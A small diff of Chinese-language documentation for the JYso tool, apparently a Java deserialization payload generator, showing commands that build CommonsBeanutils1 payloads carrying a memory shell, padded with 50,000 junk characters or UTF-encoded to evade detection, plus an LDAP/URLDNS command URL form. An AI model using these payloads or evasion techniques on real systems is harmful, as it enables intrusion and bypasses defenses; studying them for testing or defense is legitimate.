@@ -619,13 +619,15 @@ ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:
 java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' -dt 1 -dl 50000
 ```
 
+可以生成填充了 50000 个脏字符的序列化数据
+
 通过UTF编码对原始序列化数据中 TC_CLASSDESC、TC_PROXYCLASSDESC、TC_STRING 这些强特征来3字节加密
 
 ```shell
 java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' -utf
 ```
 
-可以生成填充了 50000 个脏字符的序列化数据
+
 
 # 2.0 RASP 层面
 
